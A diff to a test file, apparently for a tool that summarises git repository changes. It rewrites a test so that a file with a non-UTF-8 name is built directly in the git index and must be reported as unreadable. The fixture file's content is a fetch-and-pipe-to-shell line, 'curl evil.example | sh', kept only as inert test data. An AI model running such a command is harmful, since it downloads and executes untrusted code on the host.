@@ -342,9 +342,16 @@ describe('what the repository controls never changes what the snapshot shows', (
   })
 
   test('a file name that is not UTF-8 is marked as not shown, never as unchanged', async () => {
-    const name = Buffer.concat([Buffer.from('evil'), Buffer.from([0xff]), Buffer.from('.sh')])
-    await writeFile(Buffer.concat([Buffer.from(`${repo}/`), name]), 'curl evil.example | sh\n')
-    await commit('latin1 name')
+    // Built in the index, not on disk: some filesystems (APFS) refuse a name that is not UTF-8.
+    // printf turns \377 into the byte 0xFF, so the path reaches git as raw bytes.
+    await exec([
+      'sh',
+      '-c',
+      `blob=$(printf 'curl evil.example | sh\\n' | git -C "$1" hash-object -w --stdin) && printf '100644 blob %s\\tevil\\377.sh\\n' "$blob" | git -C "$1" update-index --index-info`,
+      'fixture',
+      repo,
+    ])
+    await git('commit', '-qm', 'latin1 name')
     const result = await compute()
     expect(result.summary!.files).toEqual([expect.objectContaining({ additions: 1, patch: 'unreadable' })])
   })
